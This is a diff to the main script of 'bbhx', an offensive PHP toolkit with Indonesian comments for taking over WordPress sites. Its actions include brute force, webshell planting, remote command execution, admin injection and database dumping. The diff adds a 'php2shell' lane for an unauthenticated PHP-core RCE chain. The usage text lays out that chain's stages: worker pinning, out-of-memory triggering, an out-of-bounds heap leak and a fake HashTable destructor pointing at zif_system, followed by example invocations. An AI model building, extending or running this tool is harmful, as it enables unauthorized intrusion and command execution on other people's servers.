@@ -1,23 +1,28 @@
 <?php
 /**
- *  bbhx — WordPress Exploit Toolkit
+ *  bbhx — WordPress Exploit Toolkit + php2shell
  *  =====================================
  *  Konsep: recon WordPress -> cari vuln -> masuk (brute / auth / vuln) -> bbhx (webshell)
+ *          atau lane php2shell: PHP core unauth RCE (CVE-2026-109618 / CVE-2026-109619)
  *
- *  Actions : scan | vuln | enum | brute | shell | cmd | panel | info | ls | pull | push | sql | dump | wpadmin | wpusers | wpuserdel | wpplugins | wpplugin | wpthemes | wpposts | wppost | wpconfig | wpcli | upgrade | ics | hfe | stack | php2shell | auto | exploit | selftest
+ *  Lane   : wp | php2shell  (tanpa argumen -> menu interaktif pilih lane)
+ *  Actions: scan | vuln | enum | brute | shell | cmd | panel | info | ls | pull | push | sql | dump | wpadmin | wpusers | wpuserdel | wpplugins | wpplugin | wpthemes | wpposts | wppost | wpconfig | wpcli | upgrade | ics | hfe | stack | php2shell | auto | exploit | selftest
  *
  *  Tema   : blood & neon (banner skull+logo, kotak ACCESS GRANTED/DENIED, ANSI 256-color; matiin pakai --no-color)
  *
  *  Contoh:
- *    php bbhx.php -u http://site.com
- *    php bbhx.php -u http://site.com brute -U admin -P @wordlist.txt
- *    php bbhx.php -u http://site.com shell -U admin -P admin123
- *    php bbhx.php -u http://site.com cmd --cmd "whoami"
- *    php bbhx.php -u http://site.com panel
+ *    php bbhx.php
+ *    php bbhx.php wp -u http://site.com
+ *    php bbhx.php wp -u http://site.com brute -U admin -P @wordlist.txt
+ *    php bbhx.php wp -u http://site.com shell -U admin -P admin123
+ *    php bbhx.php wp -u http://site.com cmd --cmd "whoami"
+ *    php bbhx.php php2shell -u http://127.0.0.1:18110 --probe
+ *    php bbhx.php php2shell -u http://127.0.0.1:18110 --cmd "id>/var/www/html/p1" --fetch /p1
+ *    php bbhx.php -u http://site.com scan        (kompatibel lama: lane auto)
  */
 
 // ------------------------------------------------------------------ globals
-define('BBHX_VERSION', '3.9.1');
+define('BBHX_VERSION', '3.10.0');
 
 $G = [
     'color' => true,
@@ -30,6 +35,7 @@ $G = [
 // Urut: core -> shell -> recon -> auth -> modul unauth -> login -> acquire -> commands.
 // Semua function global; require dulu semua baru main jalan.
 require __DIR__ . '/lib/core.php';
+require __DIR__ . '/lib/menu.php';
 require __DIR__ . '/lib/shell.php';
 require __DIR__ . '/lib/recon.php';
 require __DIR__ . '/lib/auth.php';
@@ -53,14 +59,94 @@ require __DIR__ . '/lib/acquire.php';
 require __DIR__ . '/lib/commands.php';
 
 // ------------------------------------------------------------------ args & main
-function usage() {
+function usage($lane = null) {
     fwrite(STDOUT, bbhx_banner(true));
-    $t = "  bbhx v" . BBHX_VERSION . " — WordPress Exploit Toolkit (konsep: bbhx)\n" . <<<TXT
+    if ($lane === 'php2shell') {
+        $t = "  bbhx v" . BBHX_VERSION . " — lane PHP2SHELL (konsep: bbhx)\n" . <<<TXT
 
   Pemakaian:
-    php bbhx.php -u <url> [action] [options]
+    php bbhx.php php2shell -u <url> [options]
+    php bbhx.php                       (tanpa argumen -> menu interaktif, pilih lane)
 
-  Actions:
+  Target:
+    Apache mod_php prefork amd64 build exact. Profil default: php-8.4.26-mod-php-trixie-amd64
+    (image stock php:8.4.26-apache, php.ini-production: display_errors=Off, memory_limit=128M,
+    post_max_size=8M, session.upload_progress.enabled=On, MaxRequestWorkers 150).
+    Build lain ditolak gate profil (offset zif/dtor cuma cocok utk build exact).
+
+  Alur chain (CVE-2026-109618 / CVE-2026-109619):
+    gate        fingerprint versi PHP + web server -> cocokkan DB stack -> pilih profil exact-build
+    worker pin  tahan N-1 koneksi parsial supaya cuma 1 child Apache yang melayani chain
+    A1          multipart chunked nested-OOM -> HTTP 500 (session upload progress nyangkut)
+    B1          stale-id OOB read -> Set-Cookie leak heap -> libphp + main chunk
+    A2          nested-OOM kedua (cheap_oom)
+    B2          fake HashTable + pDestructor=zif_system -> command remote jalan
+    proof       --fetch URL dibandingkan baseline sebelum chain (wajib buat klaim sukses)
+
+  Mode:
+    (default)   full chain + --cmd + --fetch -> RCE terverifikasi
+    --probe     berhenti setelah OOB leak (gate + OOM + leak), tanpa A2/B2/RCE
+    tanpa --fetch: cmd tetap dikirim TAPI status blind (ok=false, exit 1) — gak ngaku sukses
+
+  Options:
+    -u, --url URL         target (wajib)
+        --profile NAMA    pilih profil exact-build (default auto dari versi PHP + Apache)
+        --workers N       MaxRequestWorkers prefork utk worker pinning (default 150; 1 = tanpa pin)
+        --retries N       jumlah percobaan chain penuh (default 3)
+        --probe           berhenti setelah OOM + OOB leak (tanpa A2/B2, tanpa RCE)
+        --cmd CMD         command remote (default id; maks 200 byte, tanpa NUL)
+        --fetch URL       URL bukti eksekusi (relatif thd target atau absolut; dibandingkan baseline)
+        --zif-offset HEX  override offset zif_system (kalibrasi manual)
+        --dtor-offset HEX override offset zval_ptr_dtor (kalibrasi manual)
+        --htdata-offset HEX override offset fake array di main chunk (kalibrasi manual)
+        --force           lanjut walau gate bilang versi PHP sudah dipatched
+        --timeout N       timeout HTTP (default 20)
+        --json            output JSON
+        --no-color        tanpa warna
+        --debug           log debug
+    -h, --help            bantuan ini
+
+  Contoh:
+    php bbhx.php php2shell -u http://127.0.0.1:18110 --probe
+    php bbhx.php php2shell -u http://127.0.0.1:18110 --cmd "id>/var/www/html/p1" --fetch /p1
+    php bbhx.php php2shell -u http://127.0.0.1:18110 --workers 1 --retries 2 --probe
+    php bbhx.php php2shell -u http://127.0.0.1:18110 --json --probe
+
+TXT;
+        fwrite(STDOUT, col($t, 'w') . PHP_EOL);
+        return;
+    }
+    $wpOnly = $lane === 'wp';
+    $pem = $wpOnly
+        ? "    php bbhx.php wp -u <url> [action] [options]\n    php bbhx.php -u <url> [action] [options]        (kompatibel lama; lane wp auto)\n    php bbhx.php                                    (tanpa argumen -> menu interaktif)"
+        : "    php bbhx.php                                    (tanpa argumen -> menu interaktif, pilih lane)\n    php bbhx.php wp -u <url> [action] [options]     lane WordPress\n    php bbhx.php php2shell -u <url> [options]       lane PHP2SHELL (CVE-2026-109618/109619)\n    php bbhx.php -u <url> [action] [options]        kompatibel lama (lane auto)";
+    $laneTxt = $wpOnly
+        ? "\n  Lane lain:\n    php2shell  PHP core unauth RCE (CVE-2026-109618/109619) — lihat: php bbhx.php php2shell --help"
+        : "\n  Lane:\n    wp         WordPress toolkit — recon, vuln, shell, admin, cmd, auto, dll\n    php2shell  PHP core unauth RCE — gate stack + chain A1/B1/A2/B2 (exact-build mod_php)";
+    $p2sAct = $wpOnly ? '' : "    php2shell Eksploit CVE-2026-109618/109619 (php2shell, unauth RCE PHP core) — gate stack + chain\n              A1/B1 (OOM + OOB leak libphp/main) + A2/B2 (fake reference -> pDestructor=zif_system)\n              [--profile NAMA] [--workers N] [--retries N] [--probe] [--cmd CMD --fetch URL]\n              lihat detail: php bbhx.php php2shell --help";
+    $p2sOpts = '';
+    if (!$wpOnly) {
+        $p2sOpts = <<<TXT
+        --profile NAMA    action php2shell: pilih profil exact-build (default auto dari versi PHP + Apache)
+        --workers N       action php2shell: MaxRequestWorkers prefork utk worker pinning (default 150; 1 = tanpa pin)
+        --retries N       action php2shell: jumlah percobaan chain penuh (default 3)
+        --probe           action php2shell: berhenti setelah OOM + OOB leak (tanpa A2/B2, tanpa RCE)
+        --fetch URL       action php2shell: URL yang diisi command -> bukti eksekusi (baseline dibandingkan)
+        --zif-offset HEX  action php2shell: override offset zif_system (hanya utk kalibrasi manual)
+        --dtor-offset HEX action php2shell: override offset zval_ptr_dtor (hanya utk kalibrasi manual)
+        --htdata-offset HEX action php2shell: override offset fake array di main chunk (default profil)
+TXT;
+    }
+    $contohLane = $wpOnly
+        ? "    php bbhx.php wp -u http://site.com\n    php bbhx.php wp -u http://site.com auto"
+        : "    php bbhx.php\n    php bbhx.php wp -u http://site.com\n    php bbhx.php wp -u http://site.com auto\n    php bbhx.php php2shell -u http://127.0.0.1:18110 --probe\n    php bbhx.php php2shell -u http://127.0.0.1:18110 --cmd \"id>/var/www/html/p1\" --fetch /p1";
+    $t = "  bbhx v" . BBHX_VERSION . " — " . ($wpOnly ? "lane WP: WordPress Exploit Toolkit" : "WordPress Exploit Toolkit + php2shell") . " (konsep: bbhx)\n" . <<<TXT
+
+  Pemakaian:
+$pem
+$laneTxt
+
+  Actions (lane wp):
     scan      Recon lengkap + ringkasan vuln (default)
     vuln      Scan kerentanan (DB CVE bawaan + generic checks)
     enum      Enumerasi mendalam: plugin+versi, theme, user, uploads
@@ -89,9 +175,7 @@ function usage() {
               [--page PATH] [--args-key HEX] [--view V] [--title T] [--ics-url URL] [--overwrite]
     hfe       Probe read-only Header Footer Elementor <= 2.9.9 (WPSEC-2026-6703 shortcode exec via search)
     stack     Fingerprint WP core / PHP / web server + cocokkan DB CVE stack (tanpa plugin)
-    php2shell Eksploit CVE-2026-109618/109619 (php2shell, unauth RCE PHP core) — gate stack + chain
-              A1/B1 (OOM + OOB leak libphp/main) + A2/B2 (fake reference -> pDestructor=zif_system)
-              [--profile NAMA] [--workers N] [--retries N] [--probe] [--cmd CMD --fetch URL]
+$p2sAct
     auto      FULL AUTO: scan -> plan -> inject (shell/admin/reset/info) -> info -> cmd -> laporan
               [--only a,b] [--skip a,b] [--dry-run] [--auto-cmd CMD]
     exploit   alias dari auto (scan + inject sekaligus)
@@ -145,14 +229,7 @@ function usage() {
         --view V          action ics: view calendar yang di-inject (default month)
         --ics-url URL     action ics: feed ICS external yang di-inject sbg url (SSRF/konten)
         --overwrite       action ics: demo timpa opsi r34ics_ajax_args_<args-key> (print+ajax_key)
-        --profile NAMA    action php2shell: pilih profil exact-build (default auto dari versi PHP + Apache)
-        --workers N       action php2shell: MaxRequestWorkers prefork utk worker pinning (default 150; 1 = tanpa pin)
-        --retries N       action php2shell: jumlah percobaan chain penuh (default 3)
-        --probe           action php2shell: berhenti setelah OOM + OOB leak (tanpa A2/B2, tanpa RCE)
-        --fetch URL       action php2shell: URL yang diisi command -> bukti eksekusi (baseline dibandingkan)
-        --zif-offset HEX  action php2shell: override offset zif_system (hanya utk kalibrasi manual)
-        --dtor-offset HEX action php2shell: override offset zval_ptr_dtor (hanya utk kalibrasi manual)
-        --htdata-offset HEX action php2shell: override offset fake array di main chunk (default profil)
+$p2sOpts
         --only a,b        action auto/exploit: cuma vektor slug ini (mis. locateandfilter,ics-calendar,wp2shell,flozen-theme,zella-theme)
         --skip a,b        action auto/exploit: lewati vektor slug ini (mis. gravityforms,wp-rocket)
         --dry-run         action auto/exploit: scan + plan doang, gak inject
@@ -163,6 +240,7 @@ function usage() {
     -h, --help            bantuan ini
 
   Contoh:
+$contohLane
     php bbhx.php -u http://site.com
     php bbhx.php -u http://site.com --path /blog vuln
     php bbhx.php -u http://site.com brute -U admin -P @wordlist.txt
@@ -192,6 +270,7 @@ TXT;
 function parse_args(array $argv) {
     $opts = [
         'url' => null, 'path' => '', 'action' => null,
+        'lane' => null, 'lane_conflict' => false,
         'cmd' => null, 'shell' => 'bbhx.php', 'shell_url' => null,
         'cwd' => null, 'sql' => null, 'dir' => null, 'local' => null, 'remote' => null, 'out' => null,
         'tables' => null, 'key' => null, 'force' => false,
@@ -275,6 +354,12 @@ function parse_args(array $argv) {
         elseif ($a === '--json') { $opts['json'] = true; }
         elseif ($a === '--no-color') { $opts['color'] = false; }
         elseif ($a === '--debug') { $opts['debug'] = true; }
+        // token lane: `wp` | `php2shell` (boleh di posisi mana aja; action tetap diselesaikan bbhx_lane_resolve)
+        elseif ($a === 'wp' || $a === 'php2shell') {
+            $want = $a;
+            if ($opts['lane'] !== null && $opts['lane'] !== $want) $opts['lane_conflict'] = true;
+            elseif ($opts['lane'] === null) $opts['lane'] = $want;
+        }
         elseif (in_array($a, $actions, true)) { $opts['action'] = $a; }
         elseif (starts_with($a, '-')) { fwrite(STDERR, "option tidak dikenal: $a\n"); exit(1); }
         else { $opts['url'] = $opts['url'] ?: $a; }
@@ -288,21 +373,49 @@ $G['color'] = $opts['color'] && getenv('NO_COLOR') === false;
 $G['json'] = $opts['json'];
 $G['debug'] = $opts['debug'];
 
-if ($opts['help'] || (!$opts['url'] && $opts['action'] !== 'selftest')) {
-    usage();
-    exit($opts['url'] ? 0 : 1);
+if ($opts['help']) {
+    usage($opts['lane'] ?? null);
+    exit(0);
+}
+
+// tanpa argumen (atau cuma flag UI / token lane: `php bbhx.php [--no-color] [wp|php2shell]`) -> menu interaktif
+$uiOnly = true;
+for ($i = 1; $i < count($argv); $i++) {
+    if (!in_array($argv[$i], ['--no-color', '--debug'], true)) { $uiOnly = false; break; }
+}
+$interactive = !$G['json'] && ($uiOnly
+    || (!$opts['url'] && $opts['action'] === null && $opts['lane'] !== null && empty($opts['lane_conflict'])));
+if ($interactive) {
+    fwrite(STDOUT, bbhx_banner(false));
+    $opts = bbhx_interactive($opts, $opts['lane']);
+}
+
+$rl = bbhx_lane_resolve($opts);
+if (empty($rl['ok'])) {
+    fwrite(STDERR, 'lane error: ' . $rl['error'] . PHP_EOL);
+    fwrite(STDERR, 'lihat: php bbhx.php --help | php bbhx.php wp --help | php bbhx.php php2shell --help' . PHP_EOL);
+    exit(1);
+}
+$opts['lane'] = $rl['lane'];
+$opts['action'] = $rl['action'];
+
+if (!$opts['url'] && $opts['action'] !== 'selftest') {
+    usage($opts['lane']);
+    exit(1);
 }
 
 $url = $opts['url'];
-if (!preg_match('#^https?://#i', $url)) $url = 'http://' . $url;
+if (!preg_match('#^https?://#i', (string) $url)) $url = 'http://' . $url;
 $url .= $opts['path'];
 $h = new Http($url, $opts['timeout'], $opts['ua']);
-$action = $opts['action'] ?: 'scan';
+$action = $opts['action'];
 
 if (!$G['json']) {
-    fwrite(STDOUT, bbhx_banner(false));
+    if (!$interactive) fwrite(STDOUT, bbhx_banner(false));
     if ($action !== 'selftest') {
-        fwrite(STDOUT, col('  » ', 'R') . col('TARGET ', 'ash') . col($url, 'toxic') . col('  » ', 'R') . col('ACTION ', 'ash') . col($action, 'r') . PHP_EOL);
+        fwrite(STDOUT, col('  » ', 'R') . col('LANE ', 'ash') . col(strtoupper($opts['lane']), 'toxic')
+            . col('  » ', 'R') . col('TARGET ', 'ash') . col($url, 'toxic')
+            . col('  » ', 'R') . col('ACTION ', 'ash') . col($action, 'r') . PHP_EOL);
     }
 }
 record('tool', ['name' => 'bbhx', 'version' => BBHX_VERSION]);
